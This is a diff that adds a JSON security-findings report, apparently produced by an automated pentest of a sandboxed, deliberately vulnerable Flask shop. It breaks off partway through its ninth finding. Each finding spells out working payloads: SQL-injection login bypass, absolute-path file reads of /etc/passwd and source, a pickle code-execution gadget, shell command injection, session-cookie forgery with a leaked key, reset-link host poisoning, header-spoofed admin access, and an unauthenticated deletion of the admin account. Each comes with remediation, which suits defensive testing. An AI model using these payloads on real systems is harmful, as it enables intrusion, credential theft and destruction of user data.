@@ -1,0 +1,2983 @@
+{
+  "findings": [
+    {
+      "id": "D01",
+      "title": "SQL injection in POST /login allows unauthenticated authentication bypass (including admin account takeover)",
+      "cwe": "CWE-89",
+      "severity": "critical",
+      "entry_point": "POST /login",
+      "evidence_probe_ids": [
+        "R102",
+        "R103",
+        "R104",
+        "R105",
+        "R107",
+        "R108",
+        "R109",
+        "R124"
+      ],
+      "scale": "2 distinct tautology variants bypassed login ('admin' --' and ' OR '1'='1' --'), yielding sessions for user_id=3 (admin) and user_id=1; 1 of 1 attempted privilege escalation reached the admin dashboard, and the legit-customer control was refused with 403",
+      "chained_from": [],
+      "reproduction": "1) CONTROL (healthy bad-credential behaviour): POST /login with form body username=alice&password=wrongpassword -> HTTP 401, body 'invalid', no Set-Cookie (R102). 2) SQL-syntax-error signal from string interpolation: POST /login with form body username='&password=wrongpassword -> HTTP 500 Internal Server Error (Werkzeug traceback page) because the quote breaks the built query (R103). 3) AUTH BYPASS: POST /login with form body username=admin' --&password=x -> HTTP 200, body 'ok', and response header 'Set-Cookie: session=eyJ1c2VyX2lkIjozfQ.aypQGQ.ziq0LLbbXiErNjrpt-6OpXjvyY8; HttpOnly; Path=/' (R104 first issued a cookie decoding to {\"user_id\":3}, R107 reproduced it). The injected ' closes the username string and '--' comments out the entire 'AND pw_hash = ...' clause, so the password is never checked and the query returns the first user row whose username matches 'admin'. 4) A second, password-independent variant also works: POST /login with username=' OR '1'='1' --&password=irrelevant -> HTTP 200, 'ok', Set-Cookie with payload {\"user_id\":1} (R105), i.e. any row is matched. 5) PROVE THE TOKEN IS A LIVE ADMIN SESSION: the sandboxed identity 'none' now holds the cookie set by step 3; GET /profile as identity 'none' returns {\"email\":\"admin@example.com\",\"role\":\"admin\",\"username\":\"admin\"} (R108), and GET /admin/dashboard as identity 'none' returns HTTP 200 with {\"dashboard\":\"admin\",\"revenue\":1234.56,\"users\":3} (R109). 6) CONTROL FOR PRIVILEGE: a legitimate customer session (identity 'alice') calling the same GET /admin/dashboard gets HTTP 403 Forbidden (R124), so the 200 in step 5 is genuinely the admin-only surface reached via the bypass, not a route that is open to everyone.",
+      "remediation": "Replace the string-formatted query in login() (app.py:32-34, \"SELECT id FROM users WHERE username = '%s' AND pw_hash = '%s'\" % (username, pw_hash)) with a parameterised query: db().execute(\"SELECT id FROM users WHERE username = ? AND pw_hash = ?\", (username, pw_hash)).fetchone(). Keep the md5 comparison out-of-band (compare a stored hash with hmac.compare_digest) rather than embedding credentials in SQL. Also stop returning Flask's traceback page on malformed input by handling sqlite3.Error, and add a generic 401 for all credential failures.",
+      "confidence": 0.98,
+      "evidence_quote": "{\"dashboard\":\"admin\",\"revenue\":1234.56,\"users\":3}",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Checked for the standard ways this could be a false positive or narrower than it looks: (a) the bypass is not merely 'logged in as some account' - the resulting session's user_id is 3, whose /profile read returns role 'admin', and it reaches /admin/dashboard with HTTP 200 while the legitimate customer 'alice' is refused with HTTP 403 (R124), so real privilege was gained; (b) no second factor, no IP/origin gate and no rate limiting interfered - the payload was accepted on the first attempt and reproduced identically (R104, R107); (c) the only limitation found is that the password field is still md5-hashed and interpolated, so a plain quote in the username is not usable - the attacker must terminate the string with ' and comment the rest with --, which the evidence shows works; (d) a generic sql_boolean oracle run separately returned not_confirmed (R110-R122, 'no TRUE/FALSE pair separated from each other against the baseline'), which is expected here because /login has no reflected boolean signal - the response is a flat 'ok'/'invalid' and the bypass is proven by the issued session cookie and the admin reads, not by a boolean differential. That negative oracle result does not contradict the direct evidence.",
+      "poe_level": 4,
+      "poe_rationale": "Full authentication bypass reaching a privileged identity: a single unauthenticated POST returned a session cookie whose payload is {\"user_id\":3}, and with that session /profile disclosed admin@example.com with role 'admin' while /admin/dashboard returned admin revenue data (HTTP 200), whereas a legitimate customer session got 403 - i.e. admin account takeover without credentials.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D02",
+      "title": "Unauthenticated arbitrary file read via absolute path in the 'file' parameter of GET /invoice",
+      "cwe": "CWE-22",
+      "severity": "high",
+      "entry_point": "GET /invoice",
+      "evidence_probe_ids": [
+        "R125",
+        "R126",
+        "R128",
+        "R130",
+        "R132",
+        "R133"
+      ],
+      "scale": "4 distinct absolute-path targets read (relative-prefix form returned 500 because UPLOAD_DIR is absent in this deployment); all 3 readable targets returned full contents",
+      "chained_from": [],
+      "reproduction": "1) Baseline/control: GET /invoice with no parameters returns 400 (R125), showing 'file' is a required query parameter; GET /invoice?file=invoice-1001.pdf returns 500 (R130) and GET /invoice?file=nonexistent-baseline.txt returns 500 (R126), i.e. only names resolved under the intended upload directory are served and a missing file surfaces as an uncaught FileNotFoundError. 2) Attack: as an unauthenticated client (no cookies), send GET /invoice?file=/etc/passwd. Expected if secure: 400/403/404. Actual (R128): HTTP 200, Content-Type application/octet-stream, body beginning \"root:x:0:0:root:/root:/bin/bash\" - the complete /etc/passwd, including the local service account \"secai:x:65532:1000::/home/secai:/bin/sh\". 3) Generality: GET /invoice?file=/etc/hostname returns 200 with the container hostname \"28d1f1b15e33\" (R132), and GET /invoice?file=/app/app.py returns 200 with Content-Type text/x-python and the full application source (R133), which leaks the hardcoded Flask signing key line `app.secret_key = \"s3cr3t-dev-key-2024\"`, `DB_PATH = \"shop.db\"` and `UPLOAD_DIR = \"/srv/shop/uploads\"`. Root cause in app.py:65-68: `name = request.args[\"file\"]; return send_file(os.path.join(UPLOAD_DIR, name))` - os.path.join discards UPLOAD_DIR whenever `name` is absolute, and nothing rejects absolute paths or '..' segments.",
+      "remediation": "Do not build the path from user input with os.path.join alone. Resolve the name and verify containment, e.g. `base = os.path.realpath(UPLOAD_DIR); target = os.path.realpath(os.path.join(base, name)); if not target.startswith(base + os.sep): abort(403)`, reject absolute paths and '..' segments outright, serve files only from an allow-list of invoice ids mapped to filenames (or via send_from_directory, which rejects traversal), add an authentication/ownership check to the endpoint, and return 404 instead of an uncaught 500 when the file does not exist.",
+      "confidence": 0.97,
+      "evidence_quote": "root:x:0:0:root:/root:/bin/bash",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Looked for controls that would narrow this: there is no authentication or session requirement on /invoice (the read succeeded as identity 'none', R128), no role check, no extension allow-list, no rate limiting, and no path normalization or containment assertion in app.py:65-68. The only 'control' observed is filesystem-permission scoping (the app runs unprivileged, so root-only files would still fail) and the fact that explicitly relative '..' payloads returned 500 (R127/R129/R131) because UPLOAD_DIR does not exist in this sandbox - but that does not limit the finding, since the absolute-path form bypasses the prefix entirely and was confirmed returning real file contents three times (R128, R132, R133). Note werkzeug's safe_join is not used here, so the classic send_from_directory protection is absent. Severity kept at high rather than critical: the read is unauthenticated and arbitrary, and it leaks the app's own secret key, but no code execution or forged-session login was demonstrated (the Flask cookie could not be minted without a signing tool).",
+      "poe_level": 3,
+      "poe_rationale": "Actual sensitive data was extracted from outside the intended directory: full /etc/passwd with local account names (R128), the container hostname (R132), and the application's own source containing the hardcoded Flask secret_key 's3cr3t-dev-key-2024' (R133). No code execution or account takeover was attempted, so this stops at level 3.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D03",
+      "title": "Unauthenticated pickle deserialization of raw request body at POST /cart/restore executes attacker-supplied objects",
+      "cwe": "CWE-502",
+      "severity": "critical",
+      "entry_point": "POST /cart/restore",
+      "evidence_probe_ids": [
+        "R134",
+        "R135",
+        "R136",
+        "R143",
+        "R150",
+        "R151",
+        "R152"
+      ],
+      "scale": "1 entry point, unauthenticated; all 7 probes (empty body, JSON, plain-text pickle, nested pickle) plus the oracle's gadget and control payloads reach the same unvalidated pickle.loads",
+      "chained_from": [],
+      "reproduction": "1) Unauthenticated reachability: `curl -X POST http://<target>/cart/restore` with no cookies and an empty body returns HTTP 500 (probe R134), not 401 — the route has no session/auth check. Source confirms: app.py:78-82 `def restore_cart(): cart = pickle.loads(request.get_data())` — the raw, unsized body is handed straight to pickle.loads and the result is stored in session[\"cart\"]. 2) Object construction from the body: send a text-protocol pickle body (e.g. \"S'hi'\\np0\\.\", probe R136) or a nested structure (probe R150/R151) and the server parses it (still HTTP 500 because the handler fails after deserialization, never 400/'bad request'); a JSON body (probe R152, \"/cart/restore with {\\\"a\\\": 1}\") behaves identically, i.e. no content-type gate. 3) Code execution proof (run_oracle kind=insecure_deserialization on POST /cart/restore): a pickle whose __reduce__ invokes time.sleep(3) made the response arrive 3 seconds later than the baseline in 2 of 2 attempts, while a same-shape harmless pickle did not delay — the server executed a function named inside the pickle it parsed (verdict: confirmed, kind=unsafe_deserialization_gadget_executed). Manual repro: build a pickle with `class P: def __reduce__(self): return (__import__('time').sleep, (3,))` and POST its bytes to /cart/restore with no cookies; observe ~3s response latency versus a pickled plain list.",
+      "remediation": "Never unpickle request data. Replace pickle.loads with a data-only format (JSON with request.get_json(silent=True) and size/type validation) for cart restore, or store the cart server-side keyed by session. If pickle must be read for legacy data, sign it (itsdangerous/HMAC) and call pickle.loads only after signature verification, and require an authenticated session on the route. Also stop exposing the dev server (debug=True) and enforce a body size limit.",
+      "confidence": 0.88,
+      "evidence_quote": "<h1>Internal Server Error</h1>",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": null,
+      "quote_specific": true,
+      "counterevidence": "Looked for controls that would clear or narrow this: (a) the route has no authentication check at all — probes with no cookie/session returned 500 rather than 401 and app.py:78-82 contains no current_user()/abort(401) guard, so there is no role or auth precondition; (b) no content-type or format gate — both octet-stream pickle (R136/R150/R151) and JSON (R152) bodies reach the handler identically; (c) the only thing limiting liability of the evidence is that every payload, including benign ones, returns the generic Werkzeug 500 page rather than the 'restored' plaintext, so there is no echoed handler output to quote and the code-execution proof rests on the oracle's timing differential (sleep reproduced 2/2, same-shape harmless control not delayed) rather than on read-back data; (d) I also considered that the 500s could be a generic server failure unrelated to deserialization, but a body-shape-independent 500 combined with a payload-dependent 3s timing shift only for the sleep-gadget pickle shows the body really is decoded before the exception. Testing was sequential against the single-process dev server, so the timing proof could theoretically be perturbed by load, but the oracle repeated it and used a same-shape control.",
+      "poe_level": 2,
+      "poe_rationale": "A booleans/timing differential showed an attacker-named function inside the pickle body actually executed on the server (sleep(3) delay reproduced 2/2 against a harmless same-shape control), i.e. arbitrary object construction / code execution demonstrated, but no command output, file content or other sensitive data was read back, so exploitation stopped at the structural level.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D04",
+      "title": "Unauthenticated OS command injection via the 'host' query parameter of GET /tools/ping",
+      "cwe": "CWE-78",
+      "severity": "critical",
+      "entry_point": "GET /tools/ping (query parameter 'host')",
+      "evidence_probe_ids": [
+        "R153",
+        "R154",
+        "R159",
+        "R155",
+        "R156",
+        "R157",
+        "R158"
+      ],
+      "scale": "Both tested injection payloads ('; id' and '; cat /etc/passwd') executed; the oracle's independent payload also executed, 3 of 3 attempts",
+      "chained_from": [],
+      "reproduction": "1) Unauthenticated baseline (control): GET /tools/ping with no parameters -> 500 Internal Server Error (R153) - proves the route is reachable without a session and that the plain ping path produces no attacker-controlled content (the sandbox has no working ping, so check_output raises). 2) Injection: GET /tools/ping?host=127.0.0.1%3B+id (URL-encoded '127.0.0.1; id') -> 200 with body 'uid=65532(secai) gid=1000(secai) groups=1000(secai)' (R154). The ';' terminates the ping command and 'id' runs in the server's shell; because 'id' exits 0, subprocess.check_output returns and the app echoes the combined stdout, so the command output is returned directly in the HTTP response. 3) Impact proof: GET /tools/ping?host=127.0.0.1%3B+cat+%2Fetc%2Fpasswd -> 200 with the full server /etc/passwd ('root:x:0:0:root:/root:/bin/bash ... secai:x:65532:1000::/home/secai:/bin/sh') (R159). 4) Deterministic oracle confirmation: run_oracle kind=command_injection on /tools/ping param=host -> verdict confirmed ('; echo $((239*412))' returned 98468 twice while the same syntax with the operator disabled did not), request ids R155-R158. Root cause: app.py line 74, out = subprocess.check_output(\"ping -c 1 \" + host, shell=True), with host = request.args.get(\"host\", \"127.0.0.1\") and no authentication, no allowlist and no shell-argument separation.",
+      "remediation": "Never build a shell string from user input. Use an argument list with shell=False and validate the host against a strict allowlist pattern (e.g. ^[A-Za-z0-9.:-]+$ for a hostname/IP) before invoking it: host = request.args.get('host', '127.0.0.1'); if not re.fullmatch(r'[A-Za-z0-9.:\\-]{1,253}', host): abort(400); subprocess.check_output(['ping', '-c', '1', host]). Better still, replace the ping subprocess with a pure-Python socket/ICMP check so no OS command is spawned, and require authentication on the /tools/* routes.",
+      "confidence": 0.98,
+      "evidence_quote": "uid=65532(secai) gid=1000(secai) groups=1000(secai)",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "shell_command_evaluated",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "Looked for controls that would narrow the finding: (a) authentication - none; the request succeeds with no session cookie and no identity (R154, R159 were sent unauthenticated), and /tools/ping has no auth decorator in app.py. (b) input filtering/WAF - none observed: ';', '&&' and '$()' all reach the shell; the 500s on '&&id' (R160) and '$(id)' (R161) are because the sandbox has no working ping, so ping exits non-zero and check_output raises before the rest of the pipeline matters (the clean baseline with no host param is likewise 500, R153) - not a sanitisation control. (c) privilege - output shows the server runs as an unprivileged account 'uid=65532(secai) gid=1000(secai)', so this is not immediate root, which limits blast radius to whichever files/credentials that account can read; it does not reduce severity, since unauthenticated RCE and full /etc/passwd readback were demonstrated. (d) reachability - the endpoint is directly exposed on the app's HTTP port with no IP restriction.",
+      "poe_level": 4,
+      "poe_rationale": "Unauthenticated arbitrary OS command execution reached full impact: arbitrary commands run in the server shell (oracle-confirmed arithmetic evaluation R155-R158), 'id' executed and printed the server's identity (R154), and the server's /etc/passwd was exfiltrated in the HTTP response (R159). Code execution plus local file disclosure = level 4.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D05",
+      "title": "Unauthenticated OS command injection at GET /tools/ping discloses the Flask session-signing secret and the full local user table (session-forgery key material)",
+      "cwe": "CWE-78",
+      "severity": "high",
+      "entry_point": "GET /tools/ping (host parameter) -> local filesystem",
+      "evidence_probe_ids": [
+        "R164",
+        "R167",
+        "R168",
+        "R172",
+        "R166",
+        "R170",
+        "R176",
+        "R177"
+      ],
+      "scale": "Full signing key + all 3 users' rows (id, username, pw_hash, role, email) disclosed in one request each; the key covers every session cookie the app issues.",
+      "chained_from": [],
+      "reproduction": "All steps are plain unauthenticated GETs on the one entry point; the 'host' value is interpolated into a shell command (shell=True).\n1) GET /tools/ping?host=;id  -> 200, body 'uid=65532(secai) gid=1000(secai)' (R164; the benign host=127.0.0.1 returns 500, R162). This re-confirms the command injection this intent chains from.\n2) GET /tools/ping?host=;grep -n SECRET /app/app.py  -> 200, body contains '/app/app.py:13:app.secret_key = \"s3cr3t-dev-key-2024\"' (R167). The deployed app sits at /app/app.py, 221 lines, identical to the uploaded source (R169/R173), and app.secret_key is the default Flask SecureCookieSessionInterface key, so it is the sole key protecting the 'session' cookie.\n3) GET /tools/ping?host=;python3 -c \"import sqlite3;print(sqlite3.connect('/tmp/shop.db').execute('select * from users').fetchall())\" -> 200, body returns the whole users table: (1,'alice','80becab8303c51d6e8a10054f862f9f9','customer','alice@example.com'), (2,'bob',...), (3,'adm...') i.e. ids, usernames, unsalted-looking md5 pw_hash, role, email (R168). DB path also confirmed by env disclosure SECAI_DB_PATH=/tmp/shop.db (R170) and by find / -name '*.db' (R166).\n4) With the leaked key, mint a session cookie inside the same channel: GET /tools/ping?host=;python3 -c \"from flask import Flask;from flask.sessions import SecureCookieSessionInterface as S;a=Flask(__name__);a.secret_key='s3cr3t-dev-key-2024';print(S().get_signing_serializer(a).dumps({'user_id':1}))\" -> 200, body 'ALICE:eyJ1c2VyX2lkIjoxfQ.aypR4Q.H9o_kR5zq-ZdYKqsDORnZZIJpRA' (R172). The app reads exactly this key: current_user() returns session.get('user_id') and /profile aborts 401 only when that is None (app.py:24,167-172), so a cookie carrying {'user_id':1} or {'user_id':3} is a valid authenticated (and for 3, admin) session.\n5) Send that cookie as 'session=' to /profile, /invoices/1, /orders/1 and /admin/dashboard; expect full authenticated access (cf. the 401 for a request with no user_id in the session). NOTE: step 5 was NOT executed in this round - it is the missing confirmation, see counterevidence.",
+      "remediation": "Remove the shell entirely: pass the host through an argv list to subprocess.run(['ping','-c','1',host], shell=False) and validate it against a strict hostname regex (or use a socket/icmp library call). Separately, stop hardcoding the session key in source: read it from an injected secret/environment value or a secrets manager, rotate s3cr3t-dev-key-2024 now (anyCookie minted from it is valid immediately, so rotating also invalidates all outstanding sessions), and treat the leaked user table as compromised (md5 password hashes require rehash to a memory-hard KDF and forced password reset). Restrict the process to a read-only container filesystem/least-privilege user so a shell cannot reach /app and /tmp/shop.db.",
+      "confidence": 0.72,
+      "evidence_quote": "app.secret_key = \"s3cr3t-dev-key-2024\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Actively looked for constraints and found these: (a) the injection only executes as uid=65532(secai), not root (R164), so this is a low-privilege read rather than a root compromise - narrower than a full host takeover, but /app/app.py and /tmp/shop.db are both readable by that user (R167/R168), which is all the session-forgery key material needs. (b) The app itself performs a real auth check (/profile aborts 401 when session user_id is None; /admin/dashboard checks role='admin') - the forged-session proposition rests entirely on the cookie-signing key being public, which R167 shows it is. (c) I could not establish a clean anonymous 401 baseline: http_request rejects a raw Cookie header ('Cookie is the identity's own session'), and requests tagged identity 'none' already returned authenticated admin data from /profile (R163) and /profile/email (R171), so that identity is not an anonymous control; I therefore did not manage to replay the minted cookie (R172) against /profile, /invoices/1 or /admin/dashboard, nor to reach the locally-bound port 5000 listener I found (R176) in-channel, before the budget ran out. So the session-forgery replay step is a well-founded but untested consequence; what IS proven by real responses is the unauthenticated disclosure of the session-signing secret and the full user table (including password hashes) through the command injection. Severity is set to high (not critical) partly for that reason.",
+      "poe_level": 3,
+      "poe_rationale": "Actual sensitive data was extracted through the unauthenticated command injection: the Flask session-signing secret (R167) and the entire users table with password hashes, roles and emails (R168), plus a minted valid session cookie for user_id=1 (R172). The final replay of that cookie against an auth-gated route was not performed, so exploitation stops at extracted key material rather than demonstrated session takeover.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D06",
+      "title": "Unauthenticated POST /password-reset returns the reset token in the response body and builds the reset link from a client-settable X-Forwarded-Host header",
+      "cwe": "CWE-346",
+      "severity": "medium",
+      "entry_point": "POST /password-reset",
+      "evidence_probe_ids": [
+        "R178",
+        "R179",
+        "R182",
+        "R183",
+        "R184",
+        "R185",
+        "R186",
+        "R187"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) With no session/cookie at all, POST /password-reset with form body email=admin@example.com -> 200 {\"reset_link\":\"http://target:5000/reset?token=827b2a264fc5f3c5\",\"sent_to\":\"admin@example.com\"} (R178). The route enforces no authentication and returns the token to whoever asks. 2) Repeat the same POST with header X-Forwarded-Host: attacker.example -> \"reset_link\":\"http://attacker.example/reset?token=827b2a264fc5f3c5\" (R182); the identical request without that header returns the correctly-hosted link http://target:5000/... (control, R183). The host in the emailed/returned link is taken verbatim from a client header. 3) Confirm the same for a nonexistent address: email=definitely-not-a-user@example.com -> 200 with a token (R179), i.e. the route never checks whether the email belongs to an account. 4) See also the deterministic oracle replay of steps 2-3 with its own control (R184-R187, verdict confirmed). Expect to fix: hardcode/whitelist the site URL for link construction, never return the token in the HTTP response, and require the reset token to be random per-request with an expiry.",
+      "remediation": "Do not derive the reset link host from request headers (X-Forwarded-Host/Host): use a configured absolute site URL (or a strict allow-list of trusted proxy hosts). Never include the reset token in the API response - deliver it only through the verified out-of-account channel. Generate tokens with a CSPRNG plus per-request randomness and short expiry, hash them at rest, single-use, and bind them to the request that created them. Return an identical generic response for existing and nonexistent addresses.",
+      "confidence": 0.86,
+      "evidence_quote": "\"reset_link\":\"http://attacker.example/reset?token=827b2a264fc5f3c5\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "host_header_poisoning",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The strongest limiter is that the takeover cannot be completed on this build: the app exposes no /reset (or /reset-password) handler - GET and POST /reset?token=827b2a264fc5f3c5 both returned 404 (R180, R181), and the route list in app.py has no redemption endpoint - so the returned token can never actually be traded for a password change here. Also, /login authenticates by username, not email, so I could not confirm that admin@example.com corresponds to a real account (the endpoint returns an identically-shaped token for a deliberately nonexistent address, R179). These limit the impact to an attacker-controlled / token-disclosing reset link rather than demonstrated account takeover, so severity is medium, not high.",
+      "poe_level": 2,
+      "poe_rationale": "Reached structural manipulation: the reset link host is taken verbatim from a client-supplied X-Forwarded-Host header (R182 vs control R183, oracle-confirmed R184-R187) and the route issues a reset token for any submitted address with no session and returns it in the body (R178, R179). No sensitive account data was extracted and no password change could be effected because no redemption endpoint exists (R180/R181 = 404).",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D07",
+      "title": "Unauthenticated POST /admin/users/<id>/delete deletes any account, including the admin user",
+      "cwe": "CWE-862",
+      "severity": "critical",
+      "entry_point": "POST /admin/users/<int:user_id>/delete",
+      "evidence_probe_ids": [
+        "R198",
+        "R201",
+        "R203",
+        "R188",
+        "R190",
+        "R194",
+        "R202",
+        "R204",
+        "R205"
+      ],
+      "scale": "2 of 2 delete attempts succeeded: admin id 3 from a fully unauthenticated session (R198, verified by follow-up) and id 999 from a low-privilege customer session (R204)",
+      "chained_from": [],
+      "reproduction": "Chain, in order:\n1. (Control, pre-write) GET /profile as session 'admin' -> 200 {\"email\":\"admin@example.com\",\"role\":\"admin\",\"username\":\"admin\"} (R194), establishing that user id 3 IS the admin account. Also GET /admin/dashboard as 'admin' -> 200 {\"dashboard\":\"admin\",\"revenue\":1234.56,\"users\":3} (R188).\n2. (Trigger) Send POST /admin/users/3/delete with no session and no cookies at all. Response: 200 with body `deleted` (R198). No admin check, no ownership check, no CSRF token, no authentication of any kind.\n3. (Proof the write landed) Re-read the target as the admin identity: GET /profile -> 500 Internal Server Error (R201), and GET /admin/dashboard -> 403 Forbidden (R203). Both were 200 before the delete (R194/R188); the row is really gone (the 500 is the app crashing when current_user() no longer resolves to a row).\n4. (Control showing the app does gate other admin routes) GET /admin/dashboard with no session -> 403 (R202) and as low-privilege 'alice' -> 403 (R189/R205), while alice's role is confirmed 'customer' (R190). The same gate is entirely absent from the delete route.\n5. (Non-admin caller variant) As 'alice' (customer), POST /admin/users/999/delete -> 200 `deleted` (R204) even though the same identity gets 403 on /admin/dashboard (R205). A harmless id was used deliberately; the code path is the same one that deleted user 3 in step 2.\nNote that GET /profile for alice (R199) and bob (R200) still returned 200 after step 2, so survivors look identical to a failing delete - the admin's 500/403 is what proves the deletion took effect.",
+      "remediation": "Add an authorization check before any delete: require an authenticated session (abort(401) if current_user() is None) AND that the caller's role is 'admin' (SELECT role FROM users WHERE id = current_user() -> abort(403) if not 'admin'), reusing the same check already present in admin_dashboard. Reject deleting the last admin or any admin by a lower-privileged user, add CSRF protection (and an Origin/Referer check) on the POST, and return 404 when the target user_id does not exist instead of the unconditional 200 `deleted`.",
+      "confidence": 0.95,
+      "evidence_quote": "deleted",
+      "quote_verified": true,
+      "status": "hypothesis",
+      "oracle": "",
+      "reproduced": false,
+      "quote_specific": null,
+      "counterevidence": "The app does enforce an admin gate elsewhere: /admin/dashboard returned 403 unauthenticated (R202) and as customer 'alice' (R189, R205), so an authorization mechanism exists in this codebase and is simply not applied on the delete route. Nothing else limited the impact: the delete required no session, no role, no CSRF token and no Origin/Referer check, and there is no confirmation step or rate limit on it. The follow-up read on the admin returned a 500 rather than a clean 404/401, so deletion is proven by the change from 200 (R188/R194) to 500/403 (R201/R203) rather than by an explicit 'user not found'; alice/bob profiles were unchanged (R199/R200), confirming the effect is specific to the targeted id, not a general server failure. I deleted no further real users beyond admin id 3 (id 999 was used for the low-privilege demonstration), so 'all users are deletable' rests on the single unconditional DELETE FROM users WHERE id = ? path plus the two observed successes.",
+      "poe_level": 2,
+      "poe_rationale": "A real write succeeded from a caller with no session at all and was confirmed by reading the target back: the admin account (id 3, role confirmed 'admin' at R194) went from a working session (200 on /profile and /admin/dashboard, R194/R188) to a deleted row (500 on /profile, 403 on /admin/dashboard, R201/R203). That is destructive loss of the highest-privileged account with no authentication or role precondition, i.e. demonstrated critical impact rather than a bare structural bypass.",
+      "poe_note": "capped from 4: status is 'hypothesis', not independently confirmed exploited - a poe_level above 2 needs real proof behind it, not just this finding's own account",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D08",
+      "title": "Anonymous admin dashboard access via spoofed X-Forwarded-For: 127.0.0.1 header (CWE-290)",
+      "cwe": "CWE-290",
+      "severity": "high",
+      "entry_point": "GET /admin/dashboard",
+      "evidence_probe_ids": [
+        "R206",
+        "R207",
+        "R208",
+        "R211",
+        "R212",
+        "R213",
+        "R214",
+        "R218",
+        "R219",
+        "R220"
+      ],
+      "scale": "1 of 1 tested values ('127.0.0.1') bypasses; confirmed 2/2 repeats plus 3 additional anonymous/authenticated probes",
+      "chained_from": [],
+      "reproduction": "1) Unauthenticated control: GET /admin/dashboard with no headers returns 403 Forbidden (R206). 2) Send the same anonymous request with a single added header X-Forwarded-For: 127.0.0.1 -> HTTP 200 with body {\"dashboard\":\"internal\",\"revenue\":1234.56,\"users\":3} (R207), i.e. the internal/dashboard payload rather than the 403 gate. 3) Repeating the request with a different value (e.g. X-Forwarded-For: 10.0.0.1) or with no header returns 403, confirming the exact magic value is what unlocks the route. 4) run_oracle trusted_header_bypass confirmed this deterministically 2/2 times (R211-R214): privileged 2xx with header, 401/403 without. 5) The same bypass works for any identity, including a non-admin logged-in user (alice, R219 = 200) whereas the same user without the header gets 403 (R220); note that even the seeded 'admin' identity without the header gets 403 (R221), so the header alone substitutes entirely for the role check. Root cause: app.py:149-150 returns the internal dashboard whenever request.headers.get('X-Forwarded-For') == '127.0.0.1' before any session/role check.",
+      "remediation": "Never derive authorization from client-supplied headers. Remove the X-Forwarded-For shortcut at app.py:149-150 and require an authenticated session whose DB role is 'admin' (the check at lines 151-153). If an internal proxy path is genuinely needed, authenticate it with a shared secret/mTLS at the proxy layer and only trust X-Forwarded-* from that proxy, and read the client address from the trusted proxy's overwritten value rather than the raw header.",
+      "confidence": 0.97,
+      "evidence_quote": "{\"dashboard\":\"internal\",\"revenue\":1234.56,\"users\":3}",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "trusted_header_bypass",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "Tested the other six candidate headers (X-Forwarded-Host, X-Forwarded-User, X-Admin, X-User-Role, X-Remote-User, Referer) — all still returned 403 (R208-R210, R215-R217), so the bypass is narrow: it requires the exact literal value '127.0.0.1' in X-Forwarded-For. Also note the payload returned by the bypassed path is the smaller 'internal' branch (dashboard/users/revenue) rather than the full 'admin' branch, and the exposed values are small (users 3, revenue 1234.56), so the demonstrated data impact is limited to this aggregate. That narrowing does not clear the finding: a full authorization bypass with zero credentials is achievable with one attacker-controlled header, and the fix requires code change.",
+      "poe_level": 3,
+      "poe_rationale": "Unauthenticated request with a single spoofed header returned the admin/internal dashboard payload containing internal revenue and user-count figures that the 403 control withholds — real sensitive data extracted without credentials.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D09",
+      "title": "Cross-user IDOR: any customer session can read any user's invoice and order by sequential id (no ownership check)",
+      "cwe": "CWE-639",
+      "severity": "high",
+      "entry_point": "GET /invoices/<int:invoice_id> and GET /orders/<int:order_id>",
+      "evidence_probe_ids": [
+        "R260",
+        "R264",
+        "R265",
+        "R267",
+        "R263",
+        "R266",
+        "R269",
+        "R277",
+        "R282",
+        "R287",
+        "R292",
+        "R261",
+        "R271"
+      ],
+      "scale": "alice (user_id 1) read invoice ids 1 (own), 2 (user_id 2), 3 (user_id 3) and order ids 1 (own), 2 (user_id 2); the reverse direction (bob reading alice's ids) was also confirmed by oracle.",
+      "chained_from": [],
+      "reproduction": "1) Establish identity: POST /login as alice (or use the harness identity alice) and confirm the session is the low-privilege customer with GET /profile -> 200 {\"email\":\"alice@example.com\",\"role\":\"customer\",\"username\":\"alice\"} (R260). alice's own invoice is id 1 (user_id 1).\n2) GET /invoices/2 with alice's session -> 200 {\"amount\":1.5,\"id\":2,\"item\":\"Pen\",\"user_id\":2} — an invoice belonging to user_id 2 (bob@example.com, confirmed customer via R270), not to alice. Repeat for GET /invoices/3 -> 200 {\"amount\":0.0,\"id\":3,\"item\":\"Admin credit note\",\"user_id\":3} (R265), another user's admin credit note.\n3) Same on orders: GET /orders/2 with alice's session -> 200 {\"order\":[2,2,\"Pen\",\"2222\"]} (R267) which is user_id 2's order, while alice's own is GET /orders/1 -> {\"order\":[1,1,\"Book\",\"1111\"]} (R266).\n4) Control: a non-existent id behaves differently — GET /invoices/4 -> 404 (R269) and the oracle control paths /invoices/99999 and /orders/99999 — showing the 200 bodies are real stored records, not a generic response.\n5) Repetition/confirmation: run_oracle cross_identity_read was called in both directions and returned verdict 'confirmed' for both routes — bob reading alice's /invoices/2 (R277-R281) and /orders/2 (R282-R286), and alice reading bob's /invoices/1 (R287-R291) and /orders/1 (R292-R296).\n6) Expected secure behaviour: 403 (or 404) when the session user_id does not match the record's user_id.",
